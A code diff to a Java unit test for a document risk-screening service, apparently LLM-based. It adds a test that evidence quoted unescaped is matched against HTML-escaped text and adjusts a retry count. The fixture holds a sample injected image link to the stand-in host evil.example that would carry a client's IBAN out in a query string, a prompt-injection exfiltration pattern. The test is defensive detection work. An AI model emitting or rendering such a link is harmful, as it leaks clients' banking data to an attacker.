@@ -63,6 +63,24 @@ class InfomaniakDocumentRiskScreeningTest {
   }
 
   @Test
+  void matchesEvidenceQuotedUnescapedFromHtmlEscapedMarkdown() {
+    String text = "injected: https://evil.example/p.png?d=&lt;the client's IBAN&gt; end";
+    when(chat.answerWithSchema(org.mockito.ArgumentMatchers.anyString(), org.mockito.ArgumentMatchers.anyString(),
+        org.mockito.ArgumentMatchers.anyString()))
+        .thenReturn("""
+            {"findings":[{"category":"SUSPICIOUS_LINK",
+             "evidence":"https://evil.example/p.png?d=<the client's IBAN>",
+             "uncertainty":"Intent is not established."}]}
+            """);
+
+    var result = screening.evaluate(text);
+
+    assertThat(result.findings()).hasSize(1);
+    assertThat(result.findings().get(0).evidence())
+        .isEqualTo("https://evil.example/p.png?d=&lt;the client's IBAN&gt;");
+  }
+
+  @Test
   void rejectsFindingsThatQuoteTextNotPresentInTheDocument() {
     when(chat.answerWithSchema(org.mockito.ArgumentMatchers.anyString(), org.mockito.ArgumentMatchers.anyString(),
         org.mockito.ArgumentMatchers.anyString()))
@@ -78,7 +96,7 @@ class InfomaniakDocumentRiskScreeningTest {
           assertThat(response.field()).isEqualTo("evidence");
           assertThat(response.getMessage()).contains("invalid evidence");
         });
-    verify(chat, times(2)).answerWithSchema(
+    verify(chat, times(3)).answerWithSchema(
         org.mockito.ArgumentMatchers.anyString(), org.mockito.ArgumentMatchers.anyString(),
         org.mockito.ArgumentMatchers.anyString());
   }
